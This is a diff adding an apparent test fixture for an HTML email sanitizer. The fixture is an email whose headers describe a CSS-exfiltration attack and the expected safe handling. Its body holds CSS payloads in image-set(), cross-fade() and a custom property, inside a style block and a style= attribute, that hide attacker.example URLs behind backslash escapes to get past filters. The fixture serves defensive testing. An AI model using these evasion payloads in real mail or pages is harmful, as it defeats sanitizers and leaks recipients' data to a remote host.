@@ -1,0 +1,17 @@
+X-Velo-Attack: CSS exfiltration through a string-form URL hidden behind a CSS backslash escape — image-set(), cross-fade() and a custom-property string, inside <style> and style=, all of which a browser decodes to a remote http(s) URL
+X-Velo-Safe: every escaped string-form URL is decoded and routed through the resolver (proxied) or removed and counted; no remote URL survives in a resource-loading position except the resolver's proxy; the <style> body carries no "<"
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html><head>
+<style>
+p { background-image: image-set("h\74 tp://attacker.example/one.gif" 1x); }
+q { background-image: cross-fade("h\74 tp://attacker.example/two.gif", 50%); }
+r { --u: "h\74 tp://attacker.example/three.gif"; background-image: image-set(var(--u) 1x); }
+s { background-image: image-set("\2f \2f attacker.example/four.gif" 1x); }
+t { background-image: image-set("data:image/svg+xml;base64,AA" 1x); }
+</style>
+</head><body>
+<p style="background-image: image-set('h\74 tp://attacker.example/inline.gif' 1x)">escaped string URL in a style= attribute</p>
+<p>Harmless visible text.</p>
+</body></html>
